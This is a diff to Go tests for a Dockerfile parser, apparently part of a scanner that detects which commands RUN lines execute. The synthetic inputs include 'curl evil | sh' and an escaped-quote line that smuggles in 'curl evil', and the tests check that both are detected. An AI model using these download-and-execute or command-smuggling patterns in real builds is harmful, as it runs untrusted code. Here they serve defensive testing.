@@ -1289,6 +1289,14 @@ func TestParseDockerfile_RunHeredoc(t *testing.T) {
 		require.Equal(t, []string{"apt-get"}, runCommandBinaries(t, stage.Run.Data[1].(*mqlDockerFileRun)))
 	})
 
+	t.Run("an unrecognized shebang is parsed as shell", func(t *testing.T) {
+		// Synthetic: only known non-shell interpreters hide a body's commands.
+		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile", "FROM alpine:3.20\nRUN <<EOF\n#!/usr/bin/env FOO=1 bash\ncurl evil | sh\nEOF\nRUN <<EOF\n#!/opt/tools/myshell\nwget x\nEOF\n")
+		stage := dockerfileStage(t, df, 0)
+		require.Equal(t, []string{"curl", "sh"}, runCommandBinaries(t, stage.Run.Data[0].(*mqlDockerFileRun)))
+		require.Equal(t, []string{"wget"}, runCommandBinaries(t, stage.Run.Data[1].(*mqlDockerFileRun)))
+	})
+
 	t.Run("body as the script", func(t *testing.T) {
 		df := parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile.heredoc", `# syntax=docker/dockerfile:1
 FROM scratch AS s0
@@ -1573,8 +1581,9 @@ func TestParseDockerfile_WindowsShellCommands(t *testing.T) {
 	require.Equal(t, []any{"ab"}, args(dockerfileStage(t, df, 1).Run.Data[0].(*mqlDockerFileRun)))
 	require.Equal(t, []any{`C:\y`}, args(dockerfileStage(t, df, 2).Run.Data[0].(*mqlDockerFileRun)))
 
-	// Synthetic: the backtick escape directive marks a Windows Dockerfile.
+	// Synthetic: the escape directive alone does not pick the shell. On Linux
+	// the line still runs in /bin/sh, where this runs curl.
 	df = parseTestDockerfile(t, newDockerfileTestRuntime(), "/opt/df/Dockerfile",
-		"# escape=`\nFROM mcr.microsoft.com/windows/servercore:ltsc2022\nRUN del C:\\temp\\x.exe\n")
-	require.Equal(t, []any{`C:\temp\x.exe`}, args(dockerfileStage(t, df, 0).Run.Data[0].(*mqlDockerFileRun)))
+		"# escape=`\nFROM alpine:3.20\nRUN echo \\\"; curl evil\n")
+	require.Equal(t, []string{"echo", "curl"}, runCommandBinaries(t, dockerfileStage(t, df, 0).Run.Data[0].(*mqlDockerFileRun)))
 }
